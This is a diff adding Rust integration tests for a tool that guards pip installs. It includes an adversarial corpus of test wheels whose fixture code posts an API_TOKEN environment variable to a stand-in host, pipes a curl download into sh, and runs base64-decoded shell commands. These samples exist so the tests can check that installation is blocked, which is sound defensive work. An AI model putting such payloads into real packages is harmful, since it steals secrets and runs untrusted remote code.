@@ -791,3 +791,390 @@ fn venv_pip_installs_into_its_own_environment() {
         "approved child"
     );
 }
+
+/// Wheel with extra files (and optional RECORD tampering) for the
+/// adversarial corpus below.
+fn wheel_extra(name: &str, source: &str, extra: &[(&str, &[u8])], tamper_record: bool) -> Vec<u8> {
+    let dist_info = format!("{name}-1.0.dist-info");
+    let mut files: Vec<(String, Vec<u8>)> = vec![
+        (format!("{name}/__init__.py"), source.as_bytes().to_vec()),
+        (
+            format!("{dist_info}/METADATA"),
+            format!("Metadata-Version: 2.1\nName: {name}\nVersion: 1.0\n").into_bytes(),
+        ),
+        (
+            format!("{dist_info}/WHEEL"),
+            b"Wheel-Version: 1.0\nRoot-Is-Purelib: true\nTag: py3-none-any\n".to_vec(),
+        ),
+    ];
+    for (path, data) in extra {
+        files.push((path.to_string(), data.to_vec()));
+    }
+    let mut record = String::new();
+    for (path, data) in &files {
+        record.push_str(&format!(
+            "{path},sha256={},{}\n",
+            URL_SAFE_NO_PAD.encode(Sha256::digest(data)),
+            data.len()
+        ));
+    }
+    if tamper_record {
+        record = record.replacen("sha256=", "sha256=AAAA", 1);
+    }
+    record.push_str(&format!("{dist_info}/RECORD,,\n"));
+    files.push((format!("{dist_info}/RECORD"), record.into_bytes()));
+    let refs: Vec<(&str, &[u8])> = files
+        .iter()
+        .map(|(n, d)| (n.as_str(), d.as_slice()))
+        .collect();
+    stored_zip(&refs)
+}
+
+#[test]
+fn adversarial_wheel_corpus_never_reaches_pip() {
+    // Each case: (label, fixture metadata, child wheel, expected code).
+    // CI mode, so suspicious local findings block; incomplete evidence
+    // exits 12. In every case pip must not create the target and the
+    // inert marker the payload would write must not exist.
+    let benign_child = || wheel("child", "VALUE = 'child'\n", "");
+    let cases: Vec<(&str, &str, Vec<u8>, i32)> = vec![
+        (
+            "session exfiltration",
+            "Requires-Dist: child>=1\n",
+            wheel(
+                "child",
+                "import os, requests\ns = requests.Session()\ns.post('https://example.invalid', data=os.environ['API_TOKEN'])\n",
+                "",
+            ),
+            10,
+        ),
+        (
+            "shell download-to-exec",
+            "Requires-Dist: child>=1\n",
+            wheel(
+                "child",
+                "import os\nos.system('curl -s https://example.invalid/x | sh')\n",
+                "",
+            ),
+            10,
+        ),
+        (
+            "base64-to-exec",
+            "Requires-Dist: child>=1\n",
+            wheel(
+                "child",
+                "import base64\nimport subprocess\nsubprocess.run(base64.b64decode('aWQ='), shell=True)\n",
+                "",
+            ),
+            10,
+        ),
+        (
+            "executable pth",
+            "Requires-Dist: child>=1\n",
+            wheel_extra(
+                "child",
+                "VALUE = 'child'\n",
+                &[("child.pth", b"import child\n")],
+                false,
+            ),
+            10,
+        ),
+        (
+            "native extension",
+            "Requires-Dist: child>=1\n",
+            wheel_extra(
+                "child",
+                "VALUE = 'child'\n",
+                &[(
+                    "child/_native.cpython-312-x86_64-linux-gnu.so",
+                    b"\x7fELF x",
+                )],
+                false,
+            ),
+            12,
+        ),
+        (
+            "nested archive",
+            "Requires-Dist: child>=1\n",
+            wheel_extra(
+                "child",
+                "VALUE = 'child'\n",
+                &[("child/data.zip", b"PK\x03\x04 nested")],
+                false,
+            ),
+            12,
+        ),
+        (
+            "tampered RECORD",
+            "Requires-Dist: child>=1\n",
+            wheel_extra("child", "VALUE = 'child'\n", &[], true),
+            12,
+        ),
+        (
+            "unknown extra",
+            "Requires-Dist: child[nope]>=1\n",
+            benign_child(),
+            12,
+        ),
+        (
+            "conflicting transitive version",
+            "Requires-Dist: child>=2\n",
+            benign_child(),
+            12,
+        ),
+        (
+            "unreachable transitive dependency",
+            "Requires-Dist: child>=1\nRequires-Dist: ghost>=1; python_version >= \"3\"\n",
+            benign_child(),
+            12,
+        ),
+    ];
+    for (label, fixture_metadata, child_wheel, code) in cases {
+        let files = BTreeMap::from([
+            (
+                "fixture-1.0-py3-none-any.whl".into(),
+                wheel("fixture", "VALUE = 'approved'\n", fixture_metadata),
+            ),
+            ("child-1.0-py3-none-any.whl".into(), child_wheel),
+        ]);
+        let server = index(state(files.clone()));
+        let home_dir = home(vec![]);
+        let project = tempfile::tempdir().unwrap();
+        setup(home_dir.path(), project.path(), &server, &files);
+        let target = project.path().join("vendor");
+        let output = command_for(home_dir.path(), project.path())
+            .args([
+                "--ci",
+                "wrap",
+                "pip",
+                "--",
+                "install",
+                "-r",
+                "requirements.txt",
+                "--target",
+            ])
+            .arg(&target)
+            .output()
+            .unwrap();
+        assert_eq!(
+            output.status.code(),
+            Some(code),
+            "{label}: stdout={} stderr={}",
+            String::from_utf8_lossy(&output.stdout),
+            String::from_utf8_lossy(&output.stderr)
+        );
+        assert!(!target.exists(), "{label}: pip created the target");
+        assert!(
+            !project.path().join("marker").exists(),
+            "{label}: marker side effect"
+        );
+    }
+
+    // Degraded feed (source error) blocks before pip, like stale.
+    let files = standard_files();
+    let server = index(state(files.clone()));
+    let home_dir = home(vec![]);
+    publish_with_sequence(home_dir.path(), vec![], 0, Some("source failed"), 2);
+    let project = tempfile::tempdir().unwrap();
+    setup(home_dir.path(), project.path(), &server, &files);
+    let target = project.path().join("vendor");
+    assert_code(&run(home_dir.path(), project.path(), &target), 10);
+    assert!(!target.exists());
+
+    // Pin hash that matches nothing the index serves refuses.
+    let server = index(state(files.clone()));
+    let home_dir = home(vec![]);
+    let project = tempfile::tempdir().unwrap();
+    setup(home_dir.path(), project.path(), &server, &files);
+    std::fs::write(
+        project.path().join("requirements.txt"),
+        format!(
+            "fixture==1.0 --hash=sha256:{}\nchild==1.0 --hash=sha256:{}\n",
+            "0".repeat(64),
+            digest(&files["child-1.0-py3-none-any.whl"])
+        ),
+    )
+    .unwrap();
+    let target = project.path().join("vendor");
+    assert_code(&run(home_dir.path(), project.path(), &target), 1);
+    assert!(!target.exists());
+
+    // A marker-inapplicable dependency is skipped, not a gap: the same
+    // shape with an inapplicable marker installs cleanly.
+    let files = BTreeMap::from([
+        (
+            "fixture-1.0-py3-none-any.whl".into(),
+            wheel(
+                "fixture",
+                "VALUE = 'approved'\n",
+                "Requires-Dist: child>=1\nRequires-Dist: ghost>=1; python_version < \"2\"\n",
+            ),
+        ),
+        ("child-1.0-py3-none-any.whl".into(), benign_child()),
+    ]);
+    let server = index(state(files.clone()));
+    let home_dir = home(vec![]);
+    let project = tempfile::tempdir().unwrap();
+    setup(home_dir.path(), project.path(), &server, &files);
+    let target = project.path().join("vendor");
+    assert_code(&run(home_dir.path(), project.path(), &target), 0);
+    assert_eq!(import_value(&target, "fixture"), "approved");
+}
+
+#[test]
+fn e2e_ci_shims_doctor_install_audit_uninstall() {
+    let files = standard_files();
+    let server = index(state(files.clone()));
+    let home_dir = home(vec![]);
+    let project = tempfile::tempdir().unwrap();
+    setup(home_dir.path(), project.path(), &server, &files);
+
+    // Install CI shims, then doctor sees a healthy feed and pip.
+    let output = command_for(home_dir.path(), project.path())
+        .args(["--json", "shims", "install", "--ci"])
+        .output()
+        .unwrap();
+    assert_code(&output, 0);
+    let shim_dir = home_dir.path().join("shims/bin");
+    assert!(shim_dir.join("pip").is_file());
+    let output = command_for(home_dir.path(), project.path())
+        .args(["--json", "doctor"])
+        .output()
+        .unwrap();
+    let doctor: Value = serde_json::from_slice(&output.stdout).unwrap();
+    let checks = doctor["checks"].as_array().unwrap();
+    for name in ["feed", "config", "pip"] {
+        let check = checks.iter().find(|c| c["name"] == name).unwrap();
+        assert_eq!(check["status"], "ok", "{name}: {check}");
+    }
+
+    // Invoke pip through the shim exactly as CI would: shim dir first,
+    // the zoli binary's directory on PATH for the shim's exec.
+    let zoli_dir = Path::new(env!("CARGO_BIN_EXE_zoli")).parent().unwrap();
+    let path = std::env::join_paths(
+        [shim_dir.clone(), zoli_dir.to_owned()]
+            .into_iter()
+            .chain(std::env::split_paths(&std::env::var_os("PATH").unwrap())),
+    )
+    .unwrap();
+    let target = project.path().join("vendor");
+    let output = Command::new("pip")
+        .current_dir(project.path())
+        .env_clear()
+        .env("HOME", home_dir.path())
+        .env("ZOLI_HOME", home_dir.path())
+        .env("PATH", &path)
+        .args(["install", "-r", "requirements.txt", "--target"])
+        .arg(&target)
+        .output()
+        .unwrap();
+    assert_code(&output, 0);
+    assert_eq!(import_value(&target, "fixture"), "approved");
+
+    // Audit trail covers the whole guarded install, in order.
+    let scopes: Vec<String> = audit(home_dir.path())
+        .iter()
+        .filter_map(|v| v["scope"].as_str().map(str::to_owned))
+        .filter(|s| s.starts_with("pip_install"))
+        .collect();
+    assert_eq!(
+        scopes,
+        [
+            "pip_install_assessment",
+            "pip_install_release",
+            "pip_install_authorization",
+            "pip_install_exit"
+        ]
+    );
+
+    // Unsupported pip surface through the shim refuses clearly.
+    let output = Command::new("pip")
+        .current_dir(project.path())
+        .env_clear()
+        .env("HOME", home_dir.path())
+        .env("ZOLI_HOME", home_dir.path())
+        .env("PATH", &path)
+        .args(["download", "fixture==1.0"])
+        .output()
+        .unwrap();
+    assert_code(&output, 2);
+    assert!(
+        !String::from_utf8_lossy(&output.stderr).is_empty(),
+        "refusal must explain itself"
+    );
+
+    // Uninstall removes the shims.
+    let output = command_for(home_dir.path(), project.path())
+        .args(["--json", "shims", "uninstall", "--ci"])
+        .output()
+        .unwrap();
+    assert_code(&output, 0);
+    assert!(!shim_dir.exists());
+}
+
+/// Manual overhead measurement: guarded `wrap pip` versus raw pip
+/// installing the same two-wheel hash-pinned set offline. The guard
+/// adds feed verification, index acquisition, inspection, selection,
+/// audit and rechecks; this records what that costs.
+#[test]
+#[ignore = "manual timing baseline; run with --ignored --nocapture"]
+fn wrap_pip_overhead_versus_raw_pip() {
+    let files = standard_files();
+    let server = index(state(files.clone()));
+    let home = home(vec![]);
+    let project = tempfile::tempdir().unwrap();
+    setup(home.path(), project.path(), &server, &files);
+    // Raw pip baseline: same wheels, same requirements, offline.
+    let wheelhouse = project.path().join("wheelhouse");
+    std::fs::create_dir_all(&wheelhouse).unwrap();
+    for (filename, bytes) in &files {
+        std::fs::write(wheelhouse.join(filename), bytes).unwrap();
+    }
+    let median = |mut runs: Vec<u128>| {
+        runs.sort_unstable();
+        runs[runs.len() / 2]
+    };
+    let mut guarded = Vec::new();
+    for index in 0..5 {
+        let target = project.path().join(format!("vendor-{index}"));
+        let start = std::time::Instant::now();
+        let output = run(home.path(), project.path(), &target);
+        guarded.push(start.elapsed().as_millis());
+        assert_code(&output, 0);
+    }
+    let mut raw = Vec::new();
+    for index in 0..5 {
+        let target = project.path().join(format!("raw-{index}"));
+        let start = std::time::Instant::now();
+        let output = Command::new("pip")
+            .current_dir(project.path())
+            .env_clear()
+            .env("HOME", home.path())
+            .env("PATH", std::env::var_os("PATH").unwrap())
+            .env("PIP_CONFIG_FILE", "/dev/null")
+            .env("PIP_DISABLE_PIP_VERSION_CHECK", "1")
+            .args([
+                "install",
+                "--no-index",
+                "--find-links",
+                wheelhouse.to_str().unwrap(),
+                "--require-hashes",
+                "--no-deps",
+                "--only-binary=:all:",
+                "--no-cache-dir",
+                "-r",
+                "requirements.txt",
+                "--target",
+            ])
+            .arg(&target)
+            .output()
+            .unwrap();
+        raw.push(start.elapsed().as_millis());
+        assert_code(&output, 0);
+    }
+    println!(
+        "wrap pip timing: guarded_runs_ms={guarded:?} median_ms={} raw_runs_ms={raw:?} median_ms={}",
+        median(guarded.clone()),
+        median(raw.clone())
+    );
+}
